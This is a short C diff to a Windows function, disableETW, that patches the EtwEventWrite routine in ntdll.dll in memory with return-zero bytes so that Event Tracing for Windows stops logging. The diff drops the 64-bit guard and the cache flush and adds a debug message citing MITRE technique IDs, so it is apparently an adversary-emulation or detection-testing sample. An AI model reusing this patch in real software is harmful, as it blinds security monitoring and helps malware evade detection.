@@ -15,11 +15,9 @@ void  disableETW() {
     void* pEventWrite = GetProcAddress(GetModuleHandleW(L"ntdll.dll"), (LPCSTR)sEtwEventWrite); // create pointer to EtwEventWrite function from ntdll.dll
     VirtualProtectFunction(pEventWrite, 4096, PAGE_EXECUTE_READWRITE, &oldprotect);  // make it so you can write to the EtwEventWrite function
   
-#ifdef _WIN64  // if 64bit
     memcpy(pEventWrite, "\x48\x33\xc0\xc3", 4); // xor rax rax, ret -- clear return register and return
-#endif  
     VirtualProtectFunction(pEventWrite, 4096, oldprotect, &oldprotect); // fix the protection settings that you disabled before 
-    FlushInstructionCache(GetCurrentProcess(), pEventWrite, 4096);  // flush instruction cache so that your new EtwEventWrite function is used instead
+    OutputDebugStringW(L"[KD - HARMDS] ETW has been tampered with moving forward (T1055.001, T1685)");
     return;  
 }  
 // fyi this doesn't actually change the file for real it just modifies it in memory so that things that come after won't show up in etw.... might need to figure out some other way to do things bc other stuff relies on etw 
